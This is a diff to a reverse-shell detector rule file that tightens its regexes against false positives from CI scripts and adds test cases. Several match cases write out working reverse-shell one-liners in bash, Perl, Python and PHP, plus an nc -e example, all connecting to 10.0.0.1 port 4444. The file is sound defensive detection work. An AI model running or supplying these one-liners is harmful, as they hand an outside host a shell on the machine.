@@ -90,8 +90,15 @@ labels = ["exec.reverse_shell"]
 severity = "critical"
 confidence = "high"
 
+  # Bash's /dev/tcp with a shell or its input and output wired to it, on one
+  # line. A plain port check (`echo > /dev/tcp/localhost/9092`, or
+  # `</dev/tcp/db/5432` with `2>&1`) is not a reverse shell (S16).
   [[detector.match]]
-  regex = '(?i)/dev/(tcp|udp)/[^/\s]+/\d+'
+  regex = '(?im)(>&|&>|<>)[ \t]?/dev/(tcp|udp)/[^/\s]+/\d+'
+  [[detector.match]]
+  regex = '(?im)/dev/(tcp|udp)/[^/\s]+/\d+[^\n]*(\b0>&1|\b1>&0|\b2>&0|\b0<&\d+)'
+  [[detector.match]]
+  regex = '(?im)/dev/(tcp|udp)/[^/\s]+/\d+[^\n]*\|\s*(/bin/)?(ba|z|k|da)?sh\b'
   # `nc` as a command word, its option on the same line: a script's colour
   # variable `${NC}` and a later `echo -e` are not a reverse shell (S16:
   # 20 of 911 real scripts matched the old form).
@@ -99,11 +106,15 @@ confidence = "high"
   regex = '(?im)(^|[\s;&|(`])(nc|ncat|netcat)([ \t][^;&|\n]*)?[ \t](-e|-c|--exec|--sh-exec)\s'
   [[detector.match]]
   regex = '(?i)\bsocat\b[^;&|\n]*\bexec:'
+  # Python and Perl: a socket's connect call, then within a few hundred
+  # characters its handle given to a shell. The old form spanned the whole
+  # text, so "socket" and "connect" in comments and any later "exec"
+  # matched (S16: Superset's and Docling's CI scripts).
   [[detector.match]]
-  regex = '(?i)\bsocket\b[\s\S]*\bconnect\b[\s\S]*\b(dup2|subprocess|pty\.spawn|exec|open\s*\(\s*STDIN)'
+  regex = '''(?i)\bsocket\b[\s\S]{0,400}?\bconnect\s*\([\s\S]{0,400}?(\bdup2\s*\(|\bpty\.spawn\s*\(|\bsubprocess\.\w+\s*\(\s*\[?\s*['"][^'"]*\b(ba|z|da)?sh\b|\bopen\s*\(\s*STDIN|\bexec\s*\(?\s*\{?\s*['"][^'"]*\b(ba|z|da)?sh\b)'''
   [[detector.match]]
-  # PHP and Ruby: a socket handed to a shell.
-  regex = '(?i)\b(fsockopen|TCPSocket\.(open|new))\b[\s\S]*\b(exec|system|shell_exec|passthru|proc_open|popen|spawn)\b'
+  # PHP and Ruby: a socket handed to a shell, close together.
+  regex = '(?i)\b(fsockopen|TCPSocket\.(open|new))\b[\s\S]{0,400}?\b(exec|system|shell_exec|passthru|proc_open|popen|spawn)\b'
   [[detector.match]]
   regex = '(?im)\bmkfifo\b[\s\S]*(^|[\s;&|(`])(nc|ncat|netcat)\s'
 
@@ -122,6 +133,36 @@ confidence = "high"
   [[detector.test]]
   expect = "no_match"
   facts = { "shell.cmd" = "mkfifo /tmp/p\necho -e \"${RED}failed${NC}\"" }
+  [[detector.test]]
+  expect = "match"
+  facts = { "shell.cmd" = "/bin/sh 0</dev/tcp/10.0.0.1/4444 1>&0 2>&0" }
+  [[detector.test]]
+  expect = "match"
+  facts = { "shell.cmd" = "exec 5<>/dev/tcp/10.0.0.1/4444; cat <&5 | while read l; do $l 2>&5 >&5; done" }
+  [[detector.test]]
+  expect = "match"
+  facts = { "shell.cmd" = "cat < /dev/tcp/10.0.0.1/4444 | sh" }
+  [[detector.test]]
+  expect = "match"
+  facts = { "shell.cmd" = "perl -e 'use Socket;socket(S,PF_INET,SOCK_STREAM,0);if(connect(S,sockaddr_in(4444,inet_aton(\"10.0.0.1\")))){open(STDIN,\">&S\");exec(\"/bin/sh -i\");}'" }
+  [[detector.test]]
+  expect = "match"
+  facts = { "shell.cmd" = "python3 -c 'import socket,subprocess;s=socket.socket();s.connect((\"10.0.0.1\",4444));subprocess.call([\"/bin/sh\",\"-i\"],stdin=s.fileno(),stdout=s.fileno())'" }
+  [[detector.test]]
+  expect = "match"
+  facts = { "shell.cmd" = "php -r '$s=fsockopen(\"10.0.0.1\",4444);exec(\"/bin/sh -i <&3 >&3 2>&3\");'" }
+  [[detector.test]]
+  expect = "no_match"
+  facts = { "shell.cmd" = "if nc -z localhost 9092 2>/dev/null || (echo > /dev/tcp/localhost/9092) 2>/dev/null; then\n  echo up\nfi" }
+  [[detector.test]]
+  expect = "no_match"
+  facts = { "shell.cmd" = "timeout 1 bash -c '</dev/tcp/db/5432' 2>&1 && echo open" }
+  [[detector.test]]
+  expect = "no_match"
+  facts = { "shell.cmd" = "# heavy tests surface as `socket hang up`\n# and `connect ECONNREFUSED ::1` in Node helpers\ngunicorn app:app &\nexec npm test" }
+  [[detector.test]]
+  expect = "no_match"
+  facts = { "shell.cmd" = "python -c \"\nimport socket\ns = socket.socket()\nprint(s.connect_ex(('localhost', 5001)))\n\"\necho done\nexec ./run-tests.sh" }
   [[detector.test]]
   expect = "match"
   facts = { "shell.cmd" = "nc -e /bin/sh 10.0.0.1 4444" }
